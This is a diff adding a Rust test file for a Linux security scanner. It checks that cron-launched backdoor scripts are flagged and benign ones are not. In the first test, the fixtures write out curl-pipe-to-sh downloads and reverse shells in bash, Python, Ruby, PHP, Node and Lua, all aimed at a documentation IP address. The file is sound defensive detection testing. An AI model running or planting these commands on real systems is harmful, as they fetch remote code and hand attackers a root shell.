@@ -1,0 +1,152 @@
+//! Scripts that cron starts, written in more ways: a shell line that goes on in the next one, the
+//! command texts Python hands to the system, reverse shells in Ruby, PHP, Node and Lua, a PHP
+//! script or a Java archive named after its interpreter, and a note for scripts in languages no
+//! rule reads. Ordinary scripts in the same languages stay quiet. Made-up files, with
+//! documentation addresses.
+
+use scanner::report::Report;
+use scanner::{run_scan, Config, ModuleId, ScanOptions, Severity, SysRoot};
+use std::fs;
+use std::os::unix::fs::PermissionsExt;
+use std::path::Path;
+
+fn write(root: &Path, abs: &str, content: &[u8], mode: u32) {
+    let p = root.join(abs.trim_start_matches('/'));
+    fs::create_dir_all(p.parent().expect("parent")).expect("mkdir");
+    fs::write(&p, content).expect("write");
+    fs::set_permissions(&p, fs::Permissions::from_mode(mode)).expect("chmod");
+}
+
+/// A computer whose cron runs `command` as root every minute, with `script` at `path`.
+fn cron_runs(command: &str, path: &str, script: &[u8]) -> Report {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/etc/passwd", b"root:x:0:0::/root:/bin/bash\n", 0o644);
+    write(root, "/var/lib/dpkg/info/base-passwd.list", b"/etc/passwd\n", 0o644);
+    write(root, "/etc/cron.d/job", format!("* * * * * root {command}\n").as_bytes(), 0o644);
+    write(root, path, script, 0o755);
+    let opts = ScanOptions { modules: vec![ModuleId::Persistence], ..ScanOptions::default() };
+    run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {})
+}
+
+/// The worst finding about the cron job or the script.
+fn worst(report: &Report, path: &str) -> Option<Severity> {
+    report
+        .findings
+        .iter()
+        .filter(|f| {
+            f.evidence.contains("/etc/cron.d/job")
+                || f.evidence.contains(path)
+                || f.subjects.iter().any(|s| s.contains(path))
+        })
+        .map(|f| f.severity)
+        .max()
+}
+
+fn shown(report: &Report) -> Vec<String> {
+    report.findings.iter().map(|f| format!("{} {:?} {}", f.rule, f.severity, f.title)).collect()
+}
+
+#[test]
+fn each_way_of_writing_a_backdoor_in_a_script_is_found() {
+    let rows: [(&str, &str, &str, Severity); 9] = [
+        ("/opt/a.sh", "/opt/a.sh", "#!/bin/sh\ncurl -s http://203.0.113.9/a |\nsh\n", Severity::Critical),
+        ("/opt/b.sh", "/opt/b.sh", "#!/bin/sh\ncurl -s http://203.0.113.9/a \\\n  | sh\n", Severity::Critical),
+        (
+            "/opt/c.py",
+            "/opt/c.py",
+            "#!/usr/bin/python3\nimport os\nos.system(\"bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\")\n",
+            Severity::Critical,
+        ),
+        (
+            "/opt/d.py",
+            "/opt/d.py",
+            "#!/usr/bin/python3\nimport subprocess\nsubprocess.run(\"curl -s http://203.0.113.9/x|sh\", shell=True)\n",
+            Severity::Critical,
+        ),
+        (
+            "/opt/e.rb",
+            "/opt/e.rb",
+            "#!/usr/bin/ruby\nrequire 'socket'\ns = TCPSocket.new('203.0.113.9', 4444)\nexec \"/bin/sh -i <&3 >&3 2>&3\"\n",
+            Severity::Critical,
+        ),
+        (
+            "php /opt/x.php",
+            "/opt/x.php",
+            "<?php\n$s = fsockopen('203.0.113.9', 4444);\nproc_open('/bin/sh -i', array(0 => $s, 1 => $s, 2 => $s), $p);\n",
+            Severity::Critical,
+        ),
+        (
+            "/usr/bin/ruby /opt/f.rb",
+            "/opt/f.rb",
+            "require 'socket'\nc = TCPSocket.new('203.0.113.9', 4444)\nspawn('/bin/sh', in: c, out: c, err: c)\n",
+            Severity::Critical,
+        ),
+        (
+            "node /opt/g.js",
+            "/opt/g.js",
+            "const net = require('net');\nconst cp = require('child_process');\nconst c = net.connect(4444, '203.0.113.9', () => { const sh = cp.spawn('/bin/sh', []); c.pipe(sh.stdin); sh.stdout.pipe(c); });\n",
+            Severity::Critical,
+        ),
+        (
+            "lua5.4 /opt/h.lua",
+            "/opt/h.lua",
+            "local s = require('socket').tcp()\ns:connect('203.0.113.9', 4444)\nos.execute('/bin/sh -i <&3 >&3')\n",
+            Severity::Critical,
+        ),
+    ];
+    for (command, path, script, want) in rows {
+        let report = cron_runs(command, path, script.as_bytes());
+        assert_eq!(worst(&report, path), Some(want), "{command}: {:?}", shown(&report));
+    }
+}
+
+#[test]
+fn a_java_archive_that_cron_runs_is_followed_and_checked_against_the_packages() {
+    let said = |f: &scanner::finding::Finding| {
+        f.title.contains("no package installed: /opt/x.jar")
+            || f.evidence.contains("starts a program that no package installed: /opt/x.jar")
+    };
+    let report = cron_runs("java -jar /opt/x.jar", "/opt/x.jar", b"PK\x03\x04 a made-up archive");
+    let f = report.findings.iter().find(|f| said(f)).unwrap_or_else(|| panic!("{:?}", shown(&report)));
+    assert!(f.severity >= Severity::High, "{:?}", shown(&report));
+    // its class path is no program
+    let report = cron_runs("java -cp /opt/lib Main", "/opt/lib", b"PK\x03\x04");
+    assert!(
+        !report.findings.iter().any(|f| f.evidence.contains("no package installed: /opt/lib")),
+        "{:?}",
+        shown(&report)
+    );
+}
+
+#[test]
+fn ordinary_scripts_in_the_same_languages_stay_quiet() {
+    let rows: [(&str, &str, &str); 8] = [
+        ("/opt/a.sh", "/opt/a.sh", "#!/bin/sh\nls /var/log |\n  wc -l\ntest -d /srv &&\n  echo ok\n"),
+        (
+            "/opt/c.py",
+            "/opt/c.py",
+            "#!/usr/bin/python3\nimport subprocess, socket\nsubprocess.run(['ls', '-l', '/var/log'])\nsocket.create_connection(('192.0.2.1', 25))\n",
+        ),
+        ("/opt/e.rb", "/opt/e.rb", "#!/usr/bin/ruby\nrequire 'net/http'\nputs Net::HTTP.get(URI('https://example.org/'))\nsystem('logger done')\n"),
+        ("php /opt/x.php", "/opt/x.php", "<?php\n$s = fsockopen('192.0.2.1', 25);\nfwrite($s, \"QUIT\\r\\n\");\nexec('logger mail checked');\n"),
+        ("node /opt/g.js", "/opt/g.js", "const http = require('http');\nhttp.createServer((q, r) => r.end('ok')).listen(8080);\n"),
+        ("lua /opt/h.lua", "/opt/h.lua", "print('hello')\nos.execute('logger hello')\n"),
+        ("/opt/i.rb", "/opt/i.rb", "#!/usr/bin/env ruby\n`date`\n"),
+        ("/opt/j.py", "/opt/j.py", "#!/usr/bin/python3\nimport os\nos.system('apt-get -qq update')\n"),
+    ];
+    for (command, path, script) in rows {
+        let report = cron_runs(command, path, script.as_bytes());
+        assert!(worst(&report, path).is_none_or(|s| s < Severity::High), "{command}: {:?}", shown(&report));
+    }
+}
+
+#[test]
+fn a_script_in_a_language_no_rule_reads_is_named_in_a_note() {
+    let report = cron_runs("/opt/t.tcl", "/opt/t.tcl", b"#!/usr/bin/tclsh\nputs hello\n");
+    assert!(
+        report.notes.iter().any(|n| n.contains("language no rule reads") && n.contains("/opt/t.tcl (tclsh)")),
+        "{:?}",
+        report.notes
+    );
+}
